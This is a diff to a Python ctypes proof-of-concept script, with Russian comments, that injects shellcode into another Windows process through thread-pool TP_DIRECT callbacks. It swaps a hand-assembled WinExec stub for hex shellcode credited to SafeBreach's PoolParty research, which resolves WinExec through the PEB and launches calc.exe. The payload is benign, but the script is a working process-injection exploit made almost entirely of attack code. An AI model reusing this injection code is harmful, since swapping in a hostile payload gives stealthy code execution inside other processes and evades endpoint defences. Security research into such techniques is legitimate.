@@ -190,16 +190,17 @@ def wait_for_calc(parent_pid, timeout=6):
     return None, seen
 
 
-def build_shellcode(winexec_addr, cmd_addr):
-    # mov rax, WinExec; mov rcx, cmd; mov edx, 1; sub rsp, 0x28;
-    # call rax; add rsp, 0x28; ret
-    return (b"\x48\xB8" + struct.pack("<Q", winexec_addr) +
-            b"\x48\xB9" + struct.pack("<Q", cmd_addr) +
-            b"\xBA\x01\x00\x00\x00" +
-            b"\x48\x83\xEC\x28" +
-            b"\xFF\xD0" +
-            b"\x48\x83\xC4\x28" +
-            b"\xC3")
+# Shellcode из SafeBreach PoolParty (g_Shellcode): резолвит WinExec через PEB
+# и запускает C:\Windows\System32\calc.exe. После вызова уходит в цикл EB FE.
+CALC_SHELLCODE = bytes.fromhex(
+    "e8ba000000488db89e0000004831c965488b4160488b4018488b702048ad4896"
+    "48ad488b58204d31c0448b433c4c89c24801da448b82880000004901d84831f6"
+    "418b70204801de4831c949b947657450726f634148ffc14831c08b048e4801d8"
+    "4c390875ef4831f6418b70244801de668b0c4e4831f6418b701c4801de4831d2"
+    "8b148e4801da4989d448b957696e4578656300514889e24889d94883ec3041ff"
+    "d44883c4304883c4104889c64889f94831d248ffc24883ec20ffd6ebfe488b04"
+    "24c3433a5c57696e646f77735c53797374656d33325c63616c632e65786500"
+)
 
 
 def main():
@@ -231,21 +232,17 @@ def main():
         print("VirtualAllocEx не удался:", ctypes.get_last_error())
         return
     code_val = ctypes.cast(code_addr, ctypes.c_void_p).value
-    cmd_addr = code_val + 0x100
     ctx_addr = code_val + 0x200
 
-    winexec = ctypes.cast(k32.WinExec, ctypes.c_void_p).value
-    shellcode = build_shellcode(winexec, cmd_addr)
     written = ctypes.c_size_t(0)
-    k32.WriteProcessMemory(hproc, code_addr, shellcode, len(shellcode), ctypes.byref(written))
-    cmd = b"C:\\Windows\\System32\\calc.exe\x00"
-    k32.WriteProcessMemory(hproc, ctypes.c_void_p(cmd_addr), cmd, len(cmd), ctypes.byref(written))
+    k32.WriteProcessMemory(hproc, code_addr, CALC_SHELLCODE,
+                           len(CALC_SHELLCODE), ctypes.byref(written))
 
     ctx = bytearray(0x48)
     struct.pack_into("<Q", ctx, 0x38, code_val)
     buf = (ctypes.c_char * len(ctx)).from_buffer(ctx)
     k32.WriteProcessMemory(hproc, ctypes.c_void_p(ctx_addr), buf, len(ctx), ctypes.byref(written))
-    print("Записали shellcode и TP_DIRECT: callback @ 0x%x, WinExec @ 0x%x" % (code_val, winexec))
+    print("Записали shellcode и TP_DIRECT: callback @ 0x%x" % code_val)
 
     found = None
     seen = []
